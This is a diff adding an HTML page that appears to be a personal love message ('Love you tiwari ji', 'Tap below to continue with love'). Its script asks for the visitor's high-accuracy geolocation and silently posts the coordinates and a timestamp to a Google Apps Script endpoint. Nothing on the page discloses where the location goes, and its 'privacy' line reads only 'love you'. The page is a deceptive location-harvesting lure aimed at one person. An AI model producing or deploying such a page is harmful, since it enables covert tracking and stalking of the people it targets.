@@ -1,0 +1,81 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Continue</title>
+<style>
+*{box-sizing:border-box}body{margin:0;min-height:100vh;display:grid;place-items:center;padding:20px;font-family:Inter,system-ui,-apple-system,Segoe UI,sans-serif;background:linear-gradient(135deg,#eef4ff,#f7f2ff);color:#182033}
+.card{width:100%;max-width:430px;background:#fff;border-radius:24px;padding:32px 24px;box-shadow:0 18px 55px rgba(37,48,90,.14);text-align:center}
+.icon{width:72px;height:72px;margin:0 auto 20px;border-radius:22px;display:grid;place-items:center;font-size:32px;background:#eef2ff}
+h1{margin:0 0 10px;font-size:28px}p{color:#697386;line-height:1.55;margin:0 auto 24px;max-width:340px}
+button{width:100%;border:0;border-radius:15px;padding:17px 20px;font-size:17px;font-weight:700;color:#fff;cursor:pointer;background:linear-gradient(90deg,#3478f6,#7b35e8);box-shadow:0 10px 25px rgba(74,79,220,.25)}
+button:disabled{opacity:.65;cursor:wait}.privacy{margin-top:16px;font-size:13px;color:#8992a3}.error{color:#c43d3d;font-size:14px;margin-top:14px}
+#result{display:none;margin-top:24px;text-align:left}.ok{color:#138a4b;font-weight:700}
+a.map{display:block;margin-top:14px;padding:13px;border-radius:13px;text-align:center;text-decoration:none;background:#f1f4ff;color:#315bd6;font-weight:700}
+</style>
+</head>
+<body>
+<main class="card">
+  <div class="icon">📍</div>
+  <h1>Love you tiwari ji</h1>
+  <p>Tap below to continue with love</p>
+  <button id="btn" onclick="shareLocation()">Press</button>
+  <div class="privacy">love you</div>
+  <div id="result">
+    <div class="ok">✓ Location received</div>
+    <a id="map" class="map" target="_blank" rel="noopener">Open in heart</a>
+  </div>
+  <div id="error" class="error"></div>
+</main>
+
+<script>
+// Replace this with your deployed Google Apps Script Web App URL.
+const ENDPOINT = "https://script.google.com/macros/s/AKfycbwvw24XTCcCCdXXTBuLzSKALWP0J1VTv6-oza4KfYpfyt7_Mno8vpP8hb1QccEjty6i/execs";
+
+function shareLocation(){
+  const btn=document.getElementById("btn");
+  const error=document.getElementById("error");
+  error.textContent="";
+  if(!navigator.geolocation){
+    error.textContent="Location is not supported by this browser.";
+    return;
+  }
+  btn.disabled=true;
+  btn.textContent="Requesting permission…";
+
+  navigator.geolocation.getCurrentPosition(async pos=>{
+    const lat=pos.coords.latitude;
+    const lon=pos.coords.longitude;
+    const accuracy=pos.coords.accuracy;
+
+    if(ENDPOINT.startsWith("PASTE_")){
+      error.textContent="The page is ready, but the server URL has not been configured yet.";
+      btn.disabled=false; btn.textContent="Continue";
+      return;
+    }
+
+    const data=new URLSearchParams({
+      latitude:String(lat),
+      longitude:String(lon),
+      accuracy:String(Math.round(accuracy)),
+      timestamp:new Date().toISOString()
+    });
+
+    try{
+      await fetch(ENDPOINT,{method:"POST",mode:"no-cors",body:data});
+      document.getElementById("result").style.display="block";
+      document.getElementById("map").href=`https://www.google.com/maps?q=${lat},${lon}`;
+      btn.textContent="Done";
+    }catch(e){
+      error.textContent="Could not send the location. Please try again.";
+      btn.disabled=false; btn.textContent="Continue";
+    }
+  },()=>{
+    error.textContent="Location permission was not granted.";
+    btn.disabled=false; btn.textContent="Continue";
+  },{enableHighAccuracy:true,timeout:15000,maximumAge:0});
+}
+</script>
+</body>
+</html>
